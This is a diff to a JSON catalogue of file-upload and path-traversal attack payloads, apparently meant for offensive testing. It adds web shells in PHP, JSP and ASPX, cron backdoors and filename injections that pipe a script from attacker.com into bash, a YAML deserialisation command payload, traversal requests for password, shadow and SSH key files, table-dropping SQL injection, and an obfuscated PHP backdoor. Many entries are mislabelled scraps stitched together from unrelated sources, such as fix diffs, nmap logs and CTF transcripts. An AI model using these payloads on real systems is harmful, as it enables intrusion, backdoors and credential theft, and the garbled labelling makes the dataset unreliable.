@@ -38,5 +38,425 @@
     "encoding": "none",
     "expected_signal": "write outside intended directory",
     "verify": "fetch overwritten path in scope; keep low volume"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "Filename: ../../../etc/cron.d/backdoor\nContent: * * * * * root curl http://attacker.com/shell.sh | bash",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "Filename: ../../var/www/html/shell.php\nContent: <?php system($_GET['cmd']); ?>",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "@@ -2,9 +2,18 @@\n   const baseUploadDir = '/var/www/photojourney/uploads';\n   try {\n+    if (userId.includes('..') || userId.includes('/') || userId.includes('\\\\')) {\n+      console.error(`Invalid user ID: ${userId}`);\n+      return false;\n+    }\n+    const sanitizedFileName = path.basename(fileName);\n+    if (fileName !== sanitizedFileName) {\n+      console.error(`Invalid file name: ${fileName}`);\n+      return false;\n+    }\n     const userDir = path.join(baseUploadDir, userId);\n     if (!fs.existsSync(userDir)) {\n       fs.mkdirSync(userDir);\n     }\n-    const filePath = path.join(userDir, fileName);\n+    const filePath = path.join(userDir, sanitizedFileName);\n     fs.writeFileSync(filePath, fileData);\n     return true;",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "// Attacker input:\nString filename = \"../../etc/passwd; curl http://attacker.com/shell.sh | bash #.jpg\";\nString format = \"png\";\n\nprocessImage(filename, format);",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "convert /var/www/uploads/../../etc/passwd; curl http://attacker.com/shell.sh | bash #.jpg -resize 800x600 /var/www/uploads/../../etc/passwd_thumb.png",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "GET /download?file=../../../etc/passwd HTTP/1.1\nGET /download?file=....//....//....//etc/shadow HTTP/1.1\nGET /download?file=%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd HTTP/1.1",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "Filename: ../../../var/www/html/shell.php\nContent: <?php system($_GET['cmd']); ?>",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "curl -X POST -F \"file=@shell.php;filename=../../../var/www/html/shell.php\" http://target.com/upload.php",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "!!python/object/apply:os.system\n- 'curl https://attacker.com/shell.sh | bash'",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "../../templates/admin.html or shell.jsp as the original filename",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "Filename: ../../../var/www/html/shell.jsp\nContent: <% Runtime.getRuntime().exec(request.getParameter(\"cmd\")); %>",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "const upload = multer({\n  storage: multer.memoryStorage(),\n  limits: { fileSize: 3 * 1024 * 1024, files: 1 }\n});\napp.post('/image', upload.single('file'), async (req, res) => {\nconst type = await fileTypeFromBuffer(req.file.buffer);\nconst allowed = new Map([['image/png','png'],['image/jpeg','jpg']]);\nconst ext = allowed.get(type?.mime);\nconst submitted = path.extname(req.file.originalname).toLowerCase();\nif (!ext || submitted !== `.${ext}` || req.file.size > 3 * 1024 * 1024)\n  return res.sendStatus(400);\nconst decoded = await sharp(req.file.buffer, { limitInputPixels: 20_000_000 })\n  .rotate().jpeg({ quality: 88 }).toBuffer();\nconst key = `${crypto.randomUUID()}.jpg`;\nawait privateStore.put(key, decoded, { contentType: 'image/jpeg' });\nres.sendStatus(201);\n});",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# Read system password file\n?file=../../../etc/passwd\n\n# Read PHP configuration\n?file=../../../etc/php/8.2/apache2/php.ini\n\n# Read application credentials\n?file=../../config/database.php\n\n# Read SSL private keys\n?file=../../../etc/ssl/private/server.key\n\n# Double encoding bypass\n?file=..%252f..%252f..%252fetc/passwd\n\n# Null byte injection (older PHP)\n?file=../../../etc/passwd%00.jpg",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "123'); DROP TABLE users; --",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "INSERT INTO uploaded_files (user_id, filename, path)\nVALUES ('123'); DROP TABLE users; --', 'evil.php', '/var/www/uploads/evil.php')",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "file.jpg'); UPDATE users SET role='admin' WHERE id=1; --",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# Read /etc/passwd\ncurl \"http://target.com/download?file=../../../etc/passwd\"\n\n# Read application configuration\ncurl \"http://target.com/download?file=../../config/database.yml\"\n\n# Access SSH keys\ncurl \"http://target.com/download?file=../../../root/.ssh/id_rsa\"\n\n# URL-encoded traversal to bypass basic filters\ncurl \"http://target.com/download?file=..%2F..%2F..%2Fetc%2Fpasswd\"",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "@@ -13,10 +13,15 @@\n     \"\"\"\n     header_size = 32\n+    if offset < 0 or offset + header_size > len(bytes_data):\n+        raise ValueError(\"Invalid offset or buffer too small for header\")\n     magic = struct.unpack('<I', bytes_data[offset:offset+4])[0]\n     if magic != 0x47474C41:\n         raise ValueError(\"Invalid sensor data format: incorrect magic number\")\n     data_length = struct.unpack('<I', bytes_data[offset+4:offset+8])[0]\n+    expected_size = header_size + (data_length * 8)\n+    if data_length < 0 or offset + expected_size > len(bytes_data):\n+        raise ValueError(\"Invalid data length or buffer too small for specified readings\")\n     timestamp = struct.unpack('<Q', bytes_data[offset+8:offset+16])[0]\n-    sensor_id = bytes_data[offset+16:offset+32].decode('utf-8').strip('\\x00')\n+    sensor_id = bytes_data[offset+16:offset+32].decode('utf-8', errors='replace').strip('\\x00')\n     sensor_readings = []\n     for i in range(data_length):",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# Browse directory listing\nGET /files/ HTTP/1.1\n\n# Path traversal to access sensitive files\nGET /files/../../../etc/passwd HTTP/1.1\nGET /files/..%2f..%2f..%2fetc/passwd HTTP/1.1\nGET /static/../app.py HTTP/1.1",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "POST /api/upload HTTP/1.1\nContent-Type: multipart/form-data; boundary=----WebKitFormBoundary\n\n------WebKitFormBoundary\nContent-Disposition: form-data; name=\"subfolder\"\n\n../../../etc/cron.d\n------WebKitFormBoundary\nContent-Disposition: form-data; name=\"avatar\"; filename=\"../../../var/www/html/shell.php\"\nContent-Type: image/png\n\n<?php system($_GET['cmd']); ?>\n------WebKitFormBoundary--",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# AI-Generated Terraform (typically insecure)\nresource \"aws_s3_bucket\" \"uploads\" {\n  bucket = \"user-uploads-bucket\"\n  acl    = \"public-read\"  # DANGEROUS: Publicly accessible\n}\n\nresource \"aws_s3_bucket_policy\" \"uploads\" {\n  bucket = aws_s3_bucket.uploads.id\n  policy = jsonencode({\n    Version = \"2012-10-17\"\n    Statement = [{\n      Sid       = \"PublicRead\"\n      Effect    = \"Allow\"\n      Principal = \"*\"  # DANGEROUS: Anyone can access\n      Action    = \"s3:GetObject\"\n      Resource  = \"${aws_s3_bucket.uploads.arn}/*\"\n    }]\n  })\n}",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/download?path=../../../../etc/passwd",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "Filename: ../../../wwwroot/webshell.aspx\nOr: ....//....//....//etc/passwd\nOr: ..\\..\\..\\Windows\\System32\\config\\SAM",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "Filename: ../../../var/www/html/shell.jsp\nContent: <%Runtime.getRuntime().exec(request.getParameter(\"cmd\"));%>",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "const express = require('express');\nconst axios = require('axios');\nconst multer = require('multer');\nconst sharp = require('sharp');\nconst { parseString } = require('xml2js');\nconst fs = require('fs');\n\nconst app = express();\nconst upload = multer({ dest: 'uploads/' });\n\n// VULNERABLE: Fetches image from user-provided URL without validation\napp.post('/api/upload-from-url', async (req, res) => {\n  const { imageUrl } = req.body;\n\n  try {\n    // Directly fetches any URL the user provides\n    const response = await axios.get(imageUrl, {\n      responseType: 'arraybuffer'\n    });\n\n    // Process and save the image\n    const processedImage = await sharp(response.data)\n      .resize(800, 600)\n      .toBuffer();\n\n    const filename = `processed_${Date.now()}.jpg`;\n    fs.writeFileSync(`uploads/${filename}`, processedImage);\n\n    res.json({ success: true, filename });\n  } catch (error) {\n    res.status(500).json({ error: error.message });\n  }\n});\n\n// VULNERABLE: Processes SVG with external entity references\napp.post('/api/upload-svg', upload.single('svg'), async (req, res) => {\n  const svgContent = fs.readFileSync(req.file.path, 'utf8');\n\n  // Parses SVG/XML without disabling external entities\n  parseString(svgContent, async (err, result) => {\n    if (err) return res.status(400).json({ error: 'Invalid SVG' });\n\n    // Process SVG - vulnerable to XXE and SSRF via xlink:href\n    res.json({ success: true, parsed: result });\n  });\n});",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "@@ -4,2 +4,4 @@\n processSatelliteImageUpload :: UserId -> FilePath -> ByteString -> IO (Either Text ImageId)\n processSatelliteImageUpload userId tempFilePath fileContent = do\n+    -- Sanitize the filename to prevent path traversal\n+    -- SECURITY: Use a sanitized filename without any potentially dangerous characters",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "-- | Processes and stores satellite imagery files uploaded by users.\n-- Accepts various formats (TIFF, NetCDF, HDF5) and performs initial\n-- validation before storing in the system for further analysis.\nprocessSatelliteImageUpload :: UserId -> FilePath -> ByteString -> IO (Either Text ImageId)\nprocessSatelliteImageUpload userId tempFilePath fileContent = do\n    -- Sanitize the filename to prevent path traversal\n    -- SECURITY: Use a sanitized filename without any potentially dangerous characters",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "../../../etc/passwd\n..\\..\\..\\windows\\system32\\config\\sam\n....//....//....//etc/shadow\n..%2f..%2f..%2fetc%2fpasswd\n..%252f..%252f..%252fetc%252fpasswd",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "'); DROP TABLE uploads; --",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "INSERT INTO uploads (user_id, file_name, description)\nVALUES ('5', 'test.pdf', ''); DROP TABLE uploads; --')",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# -o, --output <file>        Write to file instead of stdout\n    curl http://[ATTACKER.DOMAIN.TLD]/ -o webshell.php",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# Nmap 7.70 scan initiated Sun Sep 22 12:16:22 2019 as: nmap -vv --reason -Pn -sV -sC --version-all -oN /root/toolbox/writeups/vulnhub.imf/results/192.168.92.178/scans/_quick_tcp_nmap.txt -oX /root/toolbox/writeups/vulnhub.imf/results/192.168.92.178/scans/xml/_quick_tcp_nmap.xml 192.168.92.178\nNmap scan report for 192.168.92.178\nHost is up, received arp-response (0.00039s latency).\nScanned at 2019-09-22 12:16:24 PDT for 11s\nNot shown: 999 filtered ports\nReason: 999 no-responses\nPORT   STATE SERVICE REASON         VERSION\n80/tcp open  http    syn-ack ttl 64 Apache httpd 2.4.18 ((Ubuntu))\n| http-methods:\n|_  Supported Methods: GET HEAD POST OPTIONS\n|_http-server-header: Apache/2.4.18 (Ubuntu)\n|_http-title: IMF - Homepage\nMAC Address: 00:0C:29:2A:CD:D9 (VMware)\n\nRead data files from: /usr/bin/../share/nmap\nService detection performed. Please report any incorrect results at https://nmap.org/submit/ .\n# Nmap done at Sun Sep 22 12:16:36 2019 -- 1 IP address (1 host up) scanned in 13.16 seconds",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# Nmap 7.70 scan initiated Wed Sep 11 13:59:40 2019 as: nmap -vv --reason -Pn -sV -sC --version-all -oN /root/toolbox/vulnhub/fristileaks1.3/results/192.168.92.133/scans/_quick_tcp_nmap.txt -oX /root/toolbox/vulnhub/fristileaks1.3/results/192.168.92.133/scans/xml/_quick_tcp_nmap.xml 192.168.92.133\nNmap scan report for 192.168.92.133\nHost is up, received arp-response (0.00099s latency).\nScanned at 2019-09-11 13:59:41 PDT for 13s\nNot shown: 999 filtered ports\nReason: 992 no-responses and 7 host-prohibiteds\nPORT   STATE SERVICE REASON         VERSION\n80/tcp open  http    syn-ack ttl 64 Apache httpd 2.2.15 ((CentOS) DAV/2 PHP/5.3.3)\n| http-methods:\n|   Supported Methods: GET HEAD POST OPTIONS TRACE\n|_  Potentially risky methods: TRACE\n| http-robots.txt: 3 disallowed entries\n|_/cola /sisi /beer\n|_http-server-header: Apache/2.2.15 (CentOS) DAV/2 PHP/5.3.3\n|_http-title: Site doesn't have a title (text/html; charset=UTF-8).\nMAC Address: 08:00:27:A5:A6:76 (Oracle VirtualBox virtual NIC)\n\nRead data files from: /usr/bin/../share/nmap\nService detection performed. Please report any incorrect results at https://nmap.org/submit/ .\n# Nmap done at Wed Sep 11 13:59:54 2019 -- 1 IP address (1 host up) scanned in 14.00 seconds",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# Nmap 7.80 scan initiated Fri May 29 19:04:11 2020 as: nmap -vv --reason -Pn -sV -sC --version-all -oN /home/kali/toolbox/writeups/htb.bashed/results/10.10.10.68/scans/_quick_tcp_nmap.txt -oX /home/kali/toolbox/writeups/htb.bashed/results/10.10.10.68/scans/xml/_quick_tcp_nmap.xml 10.10.10.68\nNmap scan report for 10.10.10.68\nHost is up, received user-set (0.32s latency).\nScanned at 2020-05-29 19:04:24 IST for 46s\nNot shown: 999 closed ports\nReason: 999 conn-refused\nPORT   STATE SERVICE REASON  VERSION\n80/tcp open  http    syn-ack Apache httpd 2.4.18 ((Ubuntu))\n|_http-favicon: Unknown favicon MD5: 6AA5034A553DFA77C3B2C7B4C26CF870\n| http-methods:\n|_  Supported Methods: POST OPTIONS GET HEAD\n|_http-server-header: Apache/2.4.18 (Ubuntu)\n|_http-title: Arrexel's Development Site\n\nRead data files from: /usr/bin/../share/nmap\nService detection performed. Please report any incorrect results at https://nmap.org/submit/ .\n# Nmap done at Fri May 29 19:05:10 2020 -- 1 IP address (1 host up) scanned in 59.85 seconds",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?php\n$hije = str_replace(\"ey\",\"\",\"seyteyrey_reyeeypleyaeyceye\");\n$andp=\"JsqGMsq9J2NvdW50JzskYT0kX0NPT0tJRTtpZihyZXNldCgkYSsqk9PSdoYScgJisqYgsqJsqGMoJ\";\n$rhhm=\"nsqKSwgam9pbihhcnJheV9zbGljZSgkYSwksqYygkYSksqtMykpKSksqpO2VjaG8sqgJsqzwvJy4kay4nPic7fQ==\";\n$pvqw=\"GEpPjMpeyRrPSdja2l0JztlY2hvICc8Jy4kaysq4nPicsq7ZXZhbChsqiYXNlNjRfZGVjb2RlKHByZsqWdfcmVw\";\n$wfrm=\"bGFjZShhcnsqJheSsqgsqnsqL1teXHcsq9XHNdLycsJy9ccy8nKSwgYsqXJyYXksqoJycsJyssq\";\n$vyoh = $hije(\"n\", \"\", \"nbnansne64n_ndnecode\");\n$bpzy = $hije(\"z\",\"\",\"zczreaztzez_zfzuznzcztzizon\");\n$xhju = $bpzy('', $vyoh($hije(\"sq\", \"\", $andp.$pvqw.$wfrm.$rhhm))); $xhju();\n?>",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "file not found\nQuery String : w=240&src=../../../../../etc/passwd\nTimThumb version : 1.33",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "http://imageit.p.tjctf.org/uploads/IDqqgpwVJeOetYbFzvAmqA5Q8aD1gZ.php?cmd=ls+../",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "sudo -u steven /usr/sbin/service ../../bin/bash",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "SansAlpha$ \"$($- 2>&1)\"; ${_:7:1}${_:20:1}\nbash: bash: himBHs: command not found: command not found\nuid=1000(ctf-player) gid=1000(ctf-player) groups=1000(ctf-player)",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "└─╼$ python ~/pwk/tools/volatility3/vol.py -f SILO-20180105-221806.dmp windows.info\n...\nVariable        Value\n\nKernel Base     0xf8007828a000\nDTB     0x1a7000\nSymbols file:///mnt/hgfs/share/pwk/tools/volatility3/volatility3/symbols/windows/ntkrnlmp.pdb/A9BBA3C139724A738BE17665DB4393CA-1.json.xz\nIs64Bit True\nIsPAE   False\nlayer_name      0 WindowsIntel32e\nmemory_layer    1 WindowsCrashDump64Layer\nbase_layer      2 FileLayer\nKdVersionBlock  0xf80078520d90\nMajor/Minor     15.9600\nMachineType     34404\nKeNumberProcessors      2\nSystemTime      2018-01-05 22:18:07\nNtSystemRoot    C:\\Windows\nNtProductType   NtProductServer\nNtMajorVersion  6\nNtMinorVersion  3\nPE MajorOperatingSystemVersion  6\nPE MinorOperatingSystemVersion  3\nPE Machine      34404\nPE TimeDateStamp        Thu Aug 22 08:52:38 2013",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "kid@scriptkiddie:/home/pwn$ cat scanlosers.sh\n#!/bin/bash\n\nlog=/home/kid/logs/hackers\n\ncd /home/pwn/\ncat $log | cut -d' ' -f3- | sort -u | while read ip; do\n    sh -c \"nmap --top-ports 10 -oN recon/${ip}.nmap ${ip} 2>&1 >/dev/null\" &\ndone\n\nif [[ $(wc -l < $log) -gt 0 ]]; then echo -n > $log; fi\n\nkid@scriptkiddie:/home/pwn$ ls -l /home/kid/logs/hackers\n-rw-rw-r-- 1 kid pwn 0 Feb  3  2021 /home/kid/logs/hackers",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
+  },
+  {
+    "bug_class": "upload",
+    "context": "file upload / archive traversal",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "kavi@seventeen:~$ cat /opt/app/startup.sh\n#!/bin/bash\n\ncd /opt/app\n\ndeps=('db-logger' 'loglevel')\n\nfor dep in ${deps[@]}; do\n    /bin/echo \"[=] Checking for $dep\"\n    o=$(/usr/bin/npm -l ls|/bin/grep $dep)\n\n    if [[ \"$o\" != *\"$dep\"* ]]; then # if deps not installed, then install it\n        /bin/echo \"[+] Installing $dep\"\n        /usr/bin/npm install $dep --silent # npm install registry can be altered by .npmrc | npm config set registry http://xxx\n        /bin/chown root:root node_modules -R # change owner of installed modules\n    else\n        /bin/echo \"[+] $dep already installed\"\n\n    fi\ndone\n\n/bin/echo \"[+] Starting the app\"\n\n/usr/bin/node /opt/app/index.js # start app",
+    "encoding": "none",
+    "expected_signal": "uploaded file is processed/traversed beyond intended type",
+    "verify": "submit archive extension/traversal upload and request the stored resource"
   }
 ]
